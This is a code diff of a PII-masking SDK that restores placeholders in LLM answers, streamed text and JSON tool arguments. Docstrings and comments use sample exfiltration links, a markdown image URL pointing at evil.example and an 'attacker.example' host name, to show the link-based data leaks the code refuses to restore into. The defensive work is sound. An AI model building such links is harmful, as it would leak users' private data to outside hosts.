+        own. A string may be a JSON document, too.
+
+        ``shown``: somebody may see the document as text, where a link can go
+        on from one string into the next ones: {"a":"![x](<https://evil.example/?d=",
+        "b":"<SSN_1>>)"}. A placeholder in one has None as its new text."""
+        edits: list[_Edit] = []
+        for at, part, key in _json_parts(text):
+            spaces = spaced and not key
+            inner: Iterable[_Edit]
+            if not before and self._is_json(part.text, level + 1):
+                inner = self._json_edits(part.text, spaced=spaces, level=level + 1)
+            else:
+                inner = _in_json(part.text, self._restorable(part.text, before, spaced=spaces), _JsonScan(before))
+            edits += ((at + part.raw_at(start), at + part.raw_at(end), None if new is None else _json_inner(new))
+                      for start, end, new in inner)
+            before = ""
+        if shown:
+            blocked = self._blocked(text, [(start, end, new) for start, end, new in edits if new is not None])
+            edits = [(start, end, None if start in blocked else new) for start, end, new in edits]
+        return edits
+
+    def _json_spaces(self, text: str, level: int = 0) -> Iterator[_Edit]:
+        """A space before each string of a JSON document."""
+        for i, (at, part, _) in enumerate(_json_parts(text)):
+            if i % 2 == 0:
+                continue  # not a string
+            if not text[max(0, at - 2)].isspace():
+                yield at - 1, at - 1, " "
+            if self._is_json(part.text, level + 1):
+                for start, end, new in self._json_spaces(part.text, level + 1):
+                    yield at + part.raw_at(start), at + part.raw_at(end), new
+
+    def _is_json(self, text: str, level: int = 0) -> bool:
+        """Is ``text`` a JSON object or array that may hold a placeholder?
+        With an escape ("\\u003c" for "<", "\\nPERSON_1") the raw text may not
+        show it. ``level``: how many JSON documents ``text`` is in."""
+        if (level > _JSON_LEVELS or text.lstrip()[:1] not in ("{", "[")
+                or not ("\\" in text or self._might_have(text))):
+            return False
+        try:
+            json.loads(text)
+        except RecursionError:
+            pass  # nested too deeply to parse
+        except ValueError:
+            return False
+        return True
+
+    def _restorable(self, text: str, before: str = "", after: str = "", *, shown: str | None = None,
+                    spaced: bool = False) -> list[tuple[int, int, str]]:
+        """Each placeholder form in ``text`` to replace: start, end, real value.
+
+        ``before``, ``after``: the text around it (a stream), as far as it is
+        known; ``shown``: see ``_in_links``. ``spaced``: also "Person 1" style
+        forms. That needs the whole answer (see ``_spaced_ok``), so stream
+        pieces never do it."""
+        if not self._might_have(text):
+            return []
         # A piece that starts inside a word (a stream cut a very long word):
         # a bare PERSON_1 at its start is not a word of its own.
-        glued = bool(tail) and (tail[-1].isalnum() or tail[-1] in "_\\")
+        glued = before[-1:].isalnum() or before[-1:] in ("_", "\\")
+        edits = [(start, m.end(), value) for m, start, value, _ in self._found(text + after, spaced)
+                 if value is not None and not (glued and m.start() == 0 and m.group(0)[0].isalnum())]
+        blocked = self._blocked(text + after, edits, before, shown)
+        return [edit for edit in edits if edit[0] not in blocked and edit[1] <= len(text)]
 
-        def blocked(m: re.Match) -> bool:
-            if self.restore_in_urls:
-                return False
-            full, pos, end = tail + text, len(tail) + m.start(), len(tail) + m.end()
-            if in_json:
-                start = _json_string_start(full, pos)
-                return in_url(full[start:], pos - start, end - start)
-            return in_url(full, pos, end)
+    def restore_exact(self, text: str) -> str:
+        """Like ``restore_text``, for a text that the provider compares when
+        it gets it back (a signed thinking block): see ``_reversible``."""
+        return _replace(text, self._reversible(text))
 
+    def _reversible(self, text: str, before: str = "", after: str = "", *,
+                    shown: str | None = None) -> list[tuple[int, int, str]]:
+        """The placeholders of ``_restorable`` that redaction puts back the
+        way they are now: written exactly as Taintward writes them (not
+        ``EMAIL_1``), and with nothing next to them that hides the value."""
+        out = []
+        for start, end, value in self._restorable(text, before, after, shown=shown):
+            if self._by_value.get(value) != text[start:end]:
+                continue
+            left = (before + text[:start])[-_AROUND:]
+            right = self._with_values((text[end:] + after)[:_AROUND])
+            if left[-1:] in _ALNUM or right[:1] in _ALNUM:
+                continue  # detection can find a longer name there
+            if any((s.start, s.end) == (len(left), len(left) + len(value)) for s in self.find_known(left + value + right)):
+                out.append((start, end, value))
+        return out
+
+    def _blocked(self, text: str, edits: list[tuple[int, int, str]], before: str = "",
+                 shown: str | None = None) -> set[int]:
+        return _in_links(text, edits, before, shown) if edits and not self.restore_in_urls else set()
+
+    def _found(self, text: str, spaced: bool = False) -> Iterator[tuple[re.Match, int, str | None, str]]:
+        """The placeholder forms in ``text``: the match, where the placeholder
+        starts, and what ``_classify`` says."""
         if not self.tolerant:
-            def sub(m: re.Match) -> str:
+            for m in PLACEHOLDER_RE.finditer(text):
                 entry = self._entry(_canonical(m))
-                return encode(entry.value) if entry and not blocked(m) else m.group(0)
-
-            return PLACEHOLDER_RE.sub(sub, text)
-
+                yield m, m.start(), entry.value if entry else None, (
+                    "exact" if entry else self._unknown_kind(_norm_label(m.group(1))))
+            return
         ok = self._spaced_ok(text) if spaced else {}
+        for m in self._forms(text):
+            # "\\<SSN_1>": the backslash was in the text before the value
+            # ("C:\\Users\\<PERSON_1>"), not a markdown escape, which also
+            # escapes the "_" or the ">". Keep it.
+            keep = m.group(0)[0] == "\\" and _EXACT_RE.fullmatch(m.group(0), 1) is not None
+            yield m, m.start() + keep, *self._classify(m, ok)
 
-        def tolerant_sub(m: re.Match) -> str:
-            if glued and m.start() == 0 and (m.group("ulabel") or m.group("slabel")):
-                return m.group(0)
-            value = self._classify(m, ok)[0]
-            if value is None or blocked(m):
-                return m.group(0)
-            if (m.group("open") or "")[:1] == "\\" and _EXACT_RE.fullmatch(m.group(0), 1):
-                # "\<SSN_1>": the backslash was in the text before the value
-                # ("C:\Users\<PERSON_1>"), not a markdown escape, which also
-                # escapes the "_" or the ">". Keep it.
-                return "\\" + encode(value)
-            return encode(value)
+    def _with_values(self, text: str) -> str:
+        """``text`` with every placeholder restored, also in a link."""
+        return _replace(text, ((start, m.end(), value) for m, start, value, _ in self._found(text)))
 
-        return _TOLERANT_RE.sub(tolerant_sub, text)
+    def _forms(self, text: str) -> Iterator[re.Match]:
+        """The placeholder forms in ``text``, as matches of _TOLERANT_RE. In
+        "(ask PERSON_1)" the brackets belong to the text around the form,
+        unless ASK_PERSON is a label."""
+        for m in _TOLERANT_RE.finditer(text):
+            if m.group("blabel"):
+                label = _norm_label(m.group("blabel"))
+                if (self._resolve(label, m.group("bnum"), alias=True) is None
+                        and self._unknown_kind(label) == "ignore"):
+                    m = _TOLERANT_RE.search(text, m.start("blabel"), m.end("bnum")) or m
+            yield m
 
     def _might_have(self, text: str) -> bool:
         pattern = _TOLERANT_RE if self.tolerant else PLACEHOLDER_RE
@@ -570,7 +1022,7 @@ class PlaceholderMap:
         "Person N" it wrote is a placeholder of this map."""
         seen: dict[str, bool] = {}
         proper: set[str] = set()
-        for m in _TOLERANT_RE.finditer(text):
+        for m in self._forms(text):
             if m.group("slabel"):
                 label = m.group("slabel").upper()
                 known = self._entry(f"<{label}_{int(m.group('snum'))}>") is not None
@@ -632,7 +1084,8 @@ class PlaceholderMap:
         """What restoring ``text`` (a model answer, before restore) will do.
 
         ``spaced=False`` for a streamed answer: stream pieces never restore
-        "Person 1" style forms, so they count as ``lost``.
+        "Person 1" style forms, so they count as ``lost``, and nobody knows
+        yet that the text is a JSON document.
 
         Returns lists of placeholder forms (never values):
 
@@ -647,38 +1100,38 @@ class PlaceholderMap:
         * ``blocked``: known placeholders inside a link or image address,
           left as placeholders on purpose (gap G1).
         """
+        return self._diagnose(text, spaced)
+
+    def _diagnose(self, text: str, spaced: bool, kind: str = "text", level: int = 0) -> dict[str, list[str]]:
+        """``kind``: "text", "json" (see ``restore_json``), "key" or "thinking"."""
         out: dict[str, list[str]] = {"repaired": [], "lost": [], "unknown": [], "blocked": []}
         if not isinstance(text, str) or not text:
             return out
-        if text.lstrip()[:1] in ("{", "[") and self._might_have(text):
-            try:  # tool call arguments: check each string, as restore_text does
-                parsed = json.loads(text)
-            except ValueError:
-                parsed = None
-            if isinstance(parsed, (dict, list)):
-                for v in _strings(parsed):
-                    for k, found in self.diagnose(v, spaced=spaced).items():
-                        out[k].extend(found)
-                return out
-        if not self.tolerant:
-            for m in PLACEHOLDER_RE.finditer(text):
-                if self._entry(_canonical(m)) is None:
-                    label = _norm_label(m.group(1))
-                    if self._unknown_kind(label) == "unknown":
-                        out["unknown"].append(m.group(0))
-                elif not self.restore_in_urls and in_url(text, m.start(), m.end()):
-                    out["blocked"].append(m.group(0))
-        else:
-            ok = self._spaced_ok(text) if spaced else {}
-            for m in _TOLERANT_RE.finditer(text):
-                value, kind = self._classify(m, ok)
-                if value is not None and not self.restore_in_urls and in_url(text, m.start(), m.end()):
-                    kind = "blocked"
-                if kind in out:
-                    out[kind].append(m.group(0).strip())
+        # Each string on its own, as in _json_edits. A streamed text (not
+        # "spaced") was restored as text: nobody knew that it is JSON.
+        if (spaced or kind == "json") and self._is_json(text, level):
+            for _, part, key in _json_parts(text):
+                for k, found in self._diagnose(part.text, spaced, "key" if key else "text", level + 1).items():
+                    out[k].extend(found)
+            if level == 0:
+                text, edits = self._json_plan(text, spaced=spaced, shown=kind != "json")
+                out["blocked"].extend(text[start:end] for start, end, new in edits if new is None)
+            return out
+        forms = list(self._found(text, spaced and kind != "key"))
+        blocked = self._blocked(text, [(start, m.end(), value) for m, start, value, _ in forms if value is not None])
+        for m, start, _, result in forms:
+            if start in blocked:
+                result = "blocked"
+            if result in out:
+                out[result].append(m.group(0).strip())
         for m in _NUMBERLESS_RE.finditer(text):
             if _norm_label(m.group(1)) in self._labels:
                 out["lost"].append(m.group(0))
+        if kind == "key":  # {"email_1": ...}: a field name, not a lost placeholder
+            for k in ("lost", "unknown"):
+                out[k] = [form for form in out[k] if not form[0].isalnum()]
+        elif kind == "thinking":  # these stay as they are on purpose, see restore_exact
+            out["repaired"], out["lost"] = [], []
         return out
 
     def restore(self, value: Any) -> Any:
@@ -686,42 +1139,69 @@ class PlaceholderMap:
         if isinstance(value, str):
             return self.restore_text(value)
         if isinstance(value, Mapping):
-            return {k: self.restore(v) for k, v in value.items()}
+            kind = value.get("type")
+            return self._restore_keys({
+                k: self.restore_exact(v) if _is_thinking(kind, k, v)
+                else self.restore_json(v) if _is_json_field(k, v)
+                else self.restore(v) for k, v in value.items()})
         if isinstance(value, list):
             return [self.restore(v) for v in value]
         if isinstance(value, tuple):
             return tuple(self.restore(v) for v in value)
         return value
 
-    def restore_inplace(self, obj: Any, _depth: int = 0) -> Any:
+    def _restore_keys(self, doc: dict) -> dict:
+        """``doc`` with its keys restored: values in keys are masked, too. A
+        key that ``doc`` already has stays a placeholder, so no entry is lost."""
+        out: dict = {}
+        for k, v in doc.items():
+            name = self.restore_text(k, spaced=False) if isinstance(k, str) else k
+            out[k if name in doc or name in out else name] = v
+        return out
+
+    def restore_inplace(self, obj: Any, _depth: int = 0, *, json_content: bool = False) -> Any:
         """Restore placeholders inside a provider response object.
 
         Dicts and lists are changed in place, pydantic models (OpenAI and
         Anthropic SDK responses) get their fields set. Returns the object, or
-        a new value for str/tuple."""
+        a new value for str/tuple. ``json_content``: the request asked for an
+        answer in a JSON format (see ``restore_json``)."""
         if _depth > 64:
             return obj
+        kind = obj.get("type") if isinstance(obj, dict) else getattr(obj, "type", None)
+
+        def restored(v: Any, name: Any = None) -> Any:
+            if _is_thinking(kind, name, v):
+                return self.restore_exact(v)
+            if _is_json_field(name, v, json_content):
+                return self.restore_json(v)
+            return self.restore_inplace(v, _depth + 1, json_content=json_content)
+
         if isinstance(obj, str):
             return self.restore_text(obj)
         if isinstance(obj, dict):
             for k, v in list(obj.items()):
-                new = self.restore_inplace(v, _depth + 1)
+                new = restored(v, k)
                 if new is not v:
                     obj[k] = new
+            named = self._restore_keys(obj)
+            if named.keys() != obj.keys():
+                obj.clear()
+                obj.update(named)
             return obj
         if isinstance(obj, list):
             for i, v in enumerate(obj):
-                new = self.restore_inplace(v, _depth + 1)
+                new = restored(v)
                 if new is not v:
                     obj[i] = new
             return obj
         if isinstance(obj, tuple):
-            return tuple(self.restore_inplace(v, _depth + 1) for v in obj)
+            return tuple(restored(v) for v in obj)
         if hasattr(type(obj), "model_fields"):  # pydantic v2 model
             fields = dict(getattr(obj, "__dict__", {}))
             extra = getattr(obj, "__pydantic_extra__", None) or {}
             for name, v in list(fields.items()) + list(extra.items()):
-                new = self.restore_inplace(v, _depth + 1)
+                new = restored(v, name)
                 if new is not v:
                     try:
                         setattr(obj, name, new)
@@ -740,6 +1220,16 @@ class PlaceholderMap:
     def __len__(self) -> int:
         return len(self._by_placeholder)
 
+    def can_restore(self) -> bool:
+        """Can there be a value for a placeholder? The vault can have some of
+        earlier runs, and the map loads one when it meets its placeholder."""
+        return bool(self._by_placeholder) or self.subject is not None
+
+    def weight(self) -> int:
+        """About how many bytes the values take in memory."""
+        with self._lock:
+            return sum(200 + len(value) for value in self._by_value)
+
     def __contains__(self, placeholder: object) -> bool:
         return isinstance(placeholder, str) and self.lookup(placeholder) is not None
 
@@ -751,7 +1241,12 @@ class PlaceholderMap:
             self._counts.clear()
             self._reserved.clear()
             self._known.clear()
+            self._firsts, self._known_at = "", _known_at("")
             self._labels.clear()
+            self._names, self._starts, self._older = {}, [], frozenset()  # not the ones of ``names()``
+            self._named = self._weighed = 0
+            self.unmet.clear()
+            self._loaded = self._vault is None
 
     def forget_conversation(self) -> int:
         """Erase this conversation's placeholders from memory and the vault."""
@@ -764,8 +1259,33 @@ class PlaceholderMap:
         return f"PlaceholderMap({len(self)} placeholders)"
 
 
-def _plain(value: str) -> str:
-    return value
+class KnownValues:
+    """A ``PlaceholderMap`` for a message that was sent when fewer values were
+    known (see ``integrations/_history.py``). Of the known values, only those
+    of ``names`` are looked for, or all ``but`` some, so the message comes out
+    the way it was sent. Detection works as usual."""
+
+    __slots__ = ("pmap", "names", "but")
+
+    def __init__(self, pmap: PlaceholderMap, names: Collection[str] | None = None, *,
+                 but: Container[str] = ()) -> None:
+        self.pmap, self.names, self.but = pmap, names, but
+
+    def reserve(self, value: Any) -> None:
+        self.pmap.reserve(value)
+
+    def placeholder_for(self, value: str, entity_type: str | None = None,
+                        sensitivity: Sensitivity = Sensitivity.PII) -> str:
+        return self.pmap.placeholder_for(value, entity_type, sensitivity)
+
+    def knows_any(self) -> bool:
+        return self.pmap.knows_any()
+
+    def find_known(self, text: str) -> list[KnownSpan]:
+        return self.pmap.find_known(text, self)
+
+    def __contains__(self, name: object) -> bool:
+        return name in self.names if self.names is not None else name not in self.but
 
 
 def _json_string_start(s: str, pos: int) -> int:
@@ -782,9 +1302,194 @@ def _json_string_start(s: str, pos: int) -> int:
     return 0
 
 
+def _next_quote(s: str, pos: int = 0) -> int:
+    """The next quote from ``pos`` that starts or ends a JSON string, or -1."""
+    while (i := s.find('"', pos)) >= 0:
+        j = i
+        while j > pos and s[j - 1] == "\\":
+            j -= 1
+        if (i - j) % 2 == 0:
+            return i
+        pos = i + 1
+    return -1
+
+
+# "\\u003c" for "<" in JSON is common: Gemini and Ollama write it, and .NET
+# with a capital C.
+_JSON_ESCAPE = re.compile(r"\\(?:u([0-9a-fA-F]{4})|([^u]))", re.DOTALL)
+_JSON_CHARS = {"b": "\b", "f": "\f", "n": "\n", "r": "\r", "t": "\t"}
+
+
+class _JsonText:
+    """A part of a JSON string: ``raw`` as it is written, ``text`` what it
+    says. Placeholders and links are looked for in ``text``."""
+
+    def __init__(self, raw: str) -> None:
+        self.raw = raw
+        self.cut_escape = 0  # length of an escape at the end that is not complete yet
+        # Where both texts line up, after each escape.
+        self._text_at, self._raw_at = [0], [0]
+        self.text = raw
+        if "\\" not in raw:
+            return
+        out: list[str] = []
+        at = n = 0
+        for m in _JSON_ESCAPE.finditer(raw):
+            out += (raw[at:m.start()], chr(int(m[1], 16)) if m[1] else _JSON_CHARS.get(m[2], m[2]))
+            n += m.start() - at + 1
+            at = m.end()
+            self._text_at.append(n)
+            self._raw_at.append(at)
+        self.text = "".join(out) + raw[at:]
+        rest = raw.find("\\", at)
+        if 0 <= rest and len(raw) - rest < 6:
+            self.cut_escape = len(raw) - rest
+
+    def raw_at(self, pos: int) -> int:
+        """The position in ``raw`` of position ``pos`` in ``text``."""
+        i = bisect.bisect_right(self._text_at, pos) - 1
+        return self._raw_at[i] + pos - self._text_at[i]
+
+
+def _json_parts(text: str) -> Iterator[tuple[int, _JsonText, bool]]:
+    """A JSON document cut at the quotes that start and end its strings: where
+    each part starts, the part, and whether it is a key."""
+    at, inside = 0, False
+    while (end := _next_quote(text, at)) >= 0:
+        yield at, _JsonText(text[at:end]), inside and _KEY_END.match(text, end) is not None
+        at, inside = end + 1, not inside
+    yield at, _JsonText(text[at:]), False
+
+
+_KEY_END = re.compile(r'"\s*:')
+# A JSON document in a string of another one ({"body": "{\"to\": ...}"}) is
+# restored as one, up to this many levels.
+_JSON_LEVELS = 4
+
+
 def _json_inner(value: str) -> str:
     """``value`` as it is written inside a JSON string (without the quotes)."""
     return json.dumps(value, ensure_ascii=False)[1:-1]
+
+
+# JSON inside of other text: in a code block, one document per line, after some
+# words. Objects and lists in code are written like it, { name: "x", ok: True },
+# and their strings have the same escapes.
+_JSON_TOKEN = re.compile(r'[ \t\r\n]*(?:([{}\[\]:,"])|([\w.+\-$]{1,64}))?')
+_JSON_STRING = re.compile(r'[^"\\\x00-\x1f]*(?:\\[^\x00-\x1f][^"\\\x00-\x1f]*)*')
+
+
+class _JsonScan:
+    """Reads a text piece by piece and says whether it has just stopped in a
+    string of a JSON document. Any "{" or "[" can start one; it is over at
+    the first thing that JSON does not have there."""
+
+    def __init__(self, text: str = "", level: int = 0) -> None:
+        self._new = [text]  # not read yet
+        self._level = level
+        self._closing: list[str] = []  # the brackets that are still open
+        # What fits next in a document: "K" a key or "}", "V" a value or "]",
+        # "v" a value, ":", or "," for a comma or a closing bracket.
+        self._next = ""
+        self._string: _JsonScan | None = None  # reads what the open string says
+
+    def add(self, text: str) -> None:
+        self._new.append(text)
+
+    def depth(self) -> int:
+        """How many strings the text ends in: 0 after ``Hello``, 1 after
+        ``{"a": "b``, 2 after ``{"a": "{\\"b\\": \\"c``."""
+        if self._level > _JSON_LEVELS:
+            return 0
+        text = "".join(self._new)
+        self._new = [text[self._read(text):]]
+        return 0 if self._string is None else 1 + self._string.depth()
+
+    def _read(self, text: str) -> int:
+        """Reads ``text`` up to a word or an escape that may go on, and
+        returns where that is."""
+        at = 0
+        while at < len(text):
+            if self._string is not None:
+                m = _JSON_STRING.match(text, at)
+                end = m.end() if m else at
+                part = _JsonText(text[at:end])
+                cut = part.cut_escape if end == len(text) else 0
+                self._string.add(part.text[:len(part.text) - cut])
+                if end == len(text) or text[end:] == "\\":
+                    return end - cut
+                at = end
+                self._string = None
+                if text[end] == '"':
+                    at, self._next = end + 1, ":" if self._next == "K" else ","
+                else:  # a line break: no string of JSON holds one
+                    self._closing.clear()
+            elif not self._closing:
+                starts = [i for i in (text.find("{", at), text.find("[", at)) if i >= 0]
+                if not starts:
+                    return len(text)
+                self._open(text[min(starts)])
+                at = min(starts) + 1
+            else:
+                m = _JSON_TOKEN.match(text, at)
+                mark, word = (m[1], m[2]) if m else (None, None)
+                at = m.end() if m else at
+                if at == len(text) and not mark:
+                    return at - len(word or "")
+                self._token(mark or "", word is not None)
+        return at
+
+    def _open(self, bracket: str) -> None:
+        self._closing.append("}" if bracket == "{" else "]")
+        self._next = "K" if bracket == "{" else "V"
+
+    def _token(self, mark: str, word: bool) -> None:
+        if (word or mark == '"') and self._next in ("K", "V", "v"):
+            if mark:
+                self._string = _JsonScan(level=self._level + 1)
+            else:
+                self._next = ":" if self._next == "K" else ","
+        elif mark in ("{", "["):
+            if self._next not in ("V", "v"):  # maybe the start of another document
+                self._closing.clear()
+            self._open(mark)
+        elif mark == ":" == self._next:
+            self._next = "v"
+        elif mark == "," == self._next:
+            self._next = "K" if self._closing[-1] == "}" else "V"
+        elif mark == self._closing[-1] and self._next in (",", "K" if mark == "}" else "V"):
+            self._closing.pop()
+            self._next = ","
+        else:
+            self._closing.clear()
+
+
+def _in_json(text: str, edits: Iterable[tuple[int, int, str]], scan: _JsonScan) -> Iterator[tuple[int, int, str]]:
+    """``edits`` with the escapes that a value needs in JSON inside of
+    ``text``. ``scan`` has read the text before it, and reads it, too."""
+    at = 0
+    for start, end, value in edits:
+        scan.add(text[at:start])
+        at = start
+        if _json_inner(value) != value:
+            for _ in range(scan.depth()):
+                value = _json_inner(value)
+        yield start, end, value
+    scan.add(text[at:])
+
+
+# A change in a text: where it starts and ends, and the new text there. None: no change.
+_Edit = tuple[int, int, "str | None"]
+
+
+def _replace(text: str, edits: Iterable[_Edit]) -> str:
+    out: list[str] = []
+    at = 0
+    for start, end, new in edits:
+        if new is not None:
+            out += (text[at:start], new)
+            at = end
+    return "".join(out) + text[at:]
 
 
 class StreamRestorer:
@@ -793,24 +1498,33 @@ class StreamRestorer:
 
     ``push(delta)`` returns the text that is safe to emit now: it holds back
     a tail that may be the start of a placeholder (``"<SS"``, ``"[PERSON"``,
-    a word that may become ``PERSON_1``), at most ``max_hold`` characters.
-    ``flush()`` returns the rest at the end of the stream.
+    a word that may become ``PERSON_1``), at most ``max_hold`` characters, and
+    a placeholder while the text after it may still become a host name
+    (``"<SSN_1>.attacker"``). ``flush()`` returns the rest at the end of the
+    stream.
 
     ``mode="json"`` is for pieces of a JSON document (streamed tool call
-    arguments): the real value is JSON-escaped. "Person 1" style forms are
-    not restored in a stream (that needs the whole answer)."""
+    arguments), where "<" may be written as "\\u003c" and a link ends where
+    its string ends. A value that goes into a string of JSON gets JSON's
+    escapes in ``mode="text"``, too. ``mode="exact"`` is for a
+    signed thinking block (see ``PlaceholderMap.restore_exact``). "Person 1"
+    style forms are not restored in a stream (that needs the whole answer)."""
+
+    _SEEN_MIN = 1000  # keep this much text without looking whether it is needed
 
     def __init__(self, pmap: PlaceholderMap, mode: str = "text", max_hold: int = 64) -> None:
-        if mode not in ("text", "json"):
-            raise ValueError(f"mode must be 'text' or 'json', not {mode!r}")
+        if mode not in ("text", "json", "exact"):
+            raise ValueError(f"mode must be 'text', 'json' or 'exact', not {mode!r}")
         self.pmap = pmap
         self.mode = mode
         self.max_hold = max_hold
         self._pending = ""
-        # The text already emitted (as the model wrote it, last part only):
-        # tells whether a placeholder in the next piece continues a link
-        # address (gap G1).
-        self._seen = ""
+        # The text already emitted (in JSON: what the string says), as the
+        # model wrote it and with its values: tells whether a placeholder in
+        # the next piece continues a link address (gap G1). See _forget().
+        self._seen = self._shown = ""
+        self._seen_max = self._SEEN_MIN
+        self._scan = _JsonScan()  # the same text, for the escapes of a value
 
     @property
     def holding(self) -> bool:
@@ -820,66 +1534,96 @@ class StreamRestorer:
     def push(self, delta: str) -> str:
         if not delta:
             return ""
-        self._pending += delta
-        cut = _hold_from(self._pending, self.max_hold)
-        ready, self._pending = self._pending[:cut], self._pending[cut:]
-        return self._apply(ready)
+        pending = self._pending + delta
+        out: list[str] = []
+        if self.mode == "json":
+            at = 0
+            while (end := _next_quote(pending, at)) >= 0:
+                # A JSON string ends here: nothing in it can change any more.
+                out += (self._emit(pending[at:end]), '"')
+                at, self._seen, self._shown, self._scan = end + 1, "", "", _JsonScan()
+            pending = pending[at:]
+            part = _JsonText(pending)
+            known = part.text[:len(part.text) - part.cut_escape]
+            cut = self._hold_from(known)
+            held, cut = known[cut:], part.raw_at(cut)
+        else:
+            cut = self._hold_from(pending)
+            held = pending[cut:]
+        self._pending = pending[cut:]
+        out.append(self._emit(pending[:cut], held))
+        return "".join(out)
 
     def flush(self) -> str:
         rest, self._pending = self._pending, ""
-        return self._apply(rest)
+        return self._emit(rest)
 
-    def _apply(self, piece: str) -> str:
+    def _emit(self, piece: str, held: str = "") -> str:
+        """The restored ``piece``. ``held``: the text after it that is known
+        but not emitted yet."""
         if not piece:
             return piece
-        before = self._seen
-        self._seen = (self._seen + piece)[-2000:]
-        if self.mode == "json":
-            return self.pmap.restore_json_fragment(piece, before)
-        return self.pmap.restore_text(piece, before, spaced=False)
+        part = _JsonText(piece) if self.mode == "json" else None
+        before, text = self._seen, part.text if part else piece
+        find = self.pmap._reversible if self.mode == "exact" else self.pmap._restorable
+        edits = find(text, before, held, shown=self._shown)
+        self._seen += text
+        self._shown += _replace(text, ((start, end, _as_part(value)) for start, end, value in edits))
+        if len(self._seen) > self._seen_max:
+            self._forget()
+        if self.mode == "exact":
+            return _replace(piece, edits)
+        escaped = _in_json(text, edits, self._scan)
+        if part is None:
+            return _replace(piece, escaped)
+        return _replace(piece, ((part.raw_at(start), part.raw_at(end), _json_inner(value))
+                                for start, end, value in escaped))
+
+    def _forget(self) -> None:
+        """Drop the emitted text that no link of the text after it can start in."""
+        self._seen, self._shown = _still_needed(self._seen), _still_needed(self._shown)
+        self._seen_max = max(self._SEEN_MIN, 2 * len(self._seen))
+
+    def _hold_from(self, text: str) -> int:
+        """Where the text to hold back starts (``len(text)`` when nothing is
+        held): the start of a placeholder, or one whose end or whose place in a
+        host name is not known yet."""
+        start = max(0, len(text) - self.max_hold)
+        # A bare form (PERSON_1) can be cut anywhere: hold a trailing word run.
+        cut = len(text)
+        while cut > start and _wordish(text[cut - 1]):
+            cut -= 1
+        for i in range(start, cut):
+            if text[i] in _OPENERS:
+                rest = text[i:]
+                if (_PARTIAL_ENTITY.fullmatch(rest) or _PARTIAL.fullmatch(rest)
+                        or _PARTIAL_DOUBLE.fullmatch(rest)):
+                    cut = i
+                    break
+        # "<SSN_1>" and then ".attacker.example": hold each placeholder while
+        # the text after it may still become a host name. The text up to
+        # ``cut``: in "SSN_1.EMAIL_1.attacker.example" holding the second one
+        # also hides what decides about the first.
+        for m in reversed(list(_TOLERANT_RE.finditer(text, max(0, len(text) - 4 * _HOST_MAX)))):
+            if m.start() < cut and not m.group("slabel"):
+                after = text[m.end():cut]
+                if m.end() > cut or (_AFTER_PARTIAL.fullmatch(after)
+                                     or _AFTER_PARTIAL.fullmatch(self.pmap._with_values(after))):
+                    cut = m.start()
+        return cut
 
 
 # The start of a placeholder that is not finished yet: "<", "&lt", "<SSN",
 # "<SSN_1", "[PERSON", "{{EMAIL_1" ... (the same rules as the TypeScript SDK)
-_PARTIAL_ENTITY = re.compile(r"&(?:l|lt|lt;?)?")
-_PARTIAL = re.compile(rf"(?:{_OPEN})?[ \t]*[\w \-\\＿]*(?:&|&g|&gt)?")
+_PARTIAL_ENTITY = re.compile(r"\\?&(?:l|lt|lt;?)?")
+_PARTIAL = re.compile(rf"(?:{_OPEN})?[\w \t\-\\＿]*(?:&|&g|&gt)?")
 # "{{PERSON_1}" or "[[PERSON_1]": the second closing bracket may still come.
-_PARTIAL_DOUBLE = re.compile(r"(?:\{\{|\[\[)[ \t]*[\w \-\\＿]*[}\]]")
+_PARTIAL_DOUBLE = re.compile(r"(?:\{\{|\[\[)[\w \t\-\\＿]*[}\]]")
 _OPENERS = frozenset("<&[{(\\«‹〈《＜【「『")
 
 
 def _wordish(c: str) -> bool:
     return c.isalnum() or c in "_＿\\"
-
-
-def _hold_from(text: str, max_hold: int) -> int:
-    """Index from which ``text`` must be held back (``len(text)`` when none)."""
-    start = max(0, len(text) - max_hold)
-    # A bare form (PERSON_1) can be cut anywhere: hold a trailing word run.
-    cut = len(text)
-    while cut > start and _wordish(text[cut - 1]):
-        cut -= 1
-    for i in range(start, cut):
-        if text[i] in _OPENERS:
-            rest = text[i:]
-            if (_PARTIAL_ENTITY.fullmatch(rest) or _PARTIAL.fullmatch(rest)
-                    or _PARTIAL_DOUBLE.fullmatch(rest)):
-                cut = i
-                break
-    return _hold_host(text, cut)
-
-
-def _hold_host(text: str, cut: int) -> int:
-    """Do not emit a placeholder before the text after it shows whether it
-    is part of a host name ("<SSN_1>" then ".attacker.example"): hold from
-    the last placeholder when what follows it, up to ``cut``, may still
-    become one (see ``in_url``)."""
-    last = None
-    for m in _TOLERANT_RE.finditer(text, max(0, len(text) - _HOST_HOLD), cut):
-        last = m
-    if last is not None and _HOST_AFTER_PARTIAL.fullmatch(text, last.end(), cut):
-        return last.start()
-    return cut
 
 
 def _canonical(m: re.Match) -> str:
@@ -914,14 +1658,14 @@ def activate(pmap: PlaceholderMap) -> contextvars.Token:
     return _CURRENT.set(pmap)
 
 
-def deactivate(token: contextvars.Token) -> None:
+def deactivate(token: contextvars.Token, *, clear: bool = True) -> None:
     """End the scope started by ``activate``: clear the map and unset it."""
     pmap = _CURRENT.get()
     try:
         _CURRENT.reset(token)
     except ValueError:  # reset from another context
         _CURRENT.set(None)
-    if pmap is not None:
+    if pmap is not None and clear:
         pmap.clear()
 
 
@@ -954,7 +1698,8 @@ log = logging.getLogger("taintward.sdk")
 # Short on purpose: it is added to every request that has placeholders.
 INSTRUCTION = (
     "Some values in this conversation were replaced by placeholders: {names}. "
-    "Each one stands for a real value the user already gave, so it is not a blank "
+    "Later messages can have more of them. "
+    "Each one stands for a real value that was already given, so it is not a blank "
     "to fill in and it is safe to repeat. Copy each placeholder exactly as written, "
     "with the angle brackets, wherever you need that value: in text, lists, JSON, "
     "code and tool call arguments. Keep placeholders unchanged when you translate. "
@@ -1011,43 +1756,62 @@ def instruction_for(names: list[str]) -> str:
     return INSTRUCTION.format(names=text)
 
 
-def _strings_and_json(value: Any) -> Iterator[str]:
+def note_for(line: str) -> str:
+    """The same line as a text in the conversation, not in the system prompt."""
+    return f"Note from the application: {line[:1].lower()}{line[1:]}"
+
+
+def _strings_and_json(value: Any, level: int = 0) -> Iterator[str]:
     """Every string in ``value`` that may hold a placeholder form, and the
-    strings inside one that is a JSON document (tool call arguments): restore
-    reads those parsed, where "\\nPERSON_1" is a bare PERSON_1."""
-    for s in _strings(value):
-        if not _TOLERANT_RE.search(s) and not _GLUED_RE.search(s) and "\\" not in s:
-            continue
-        yield s
-        if s.lstrip()[:1] in ("{", "[") and "\\" in s:
-            try:
-                doc = json.loads(s)
-            except ValueError:
-                continue
-            yield from _strings(doc)
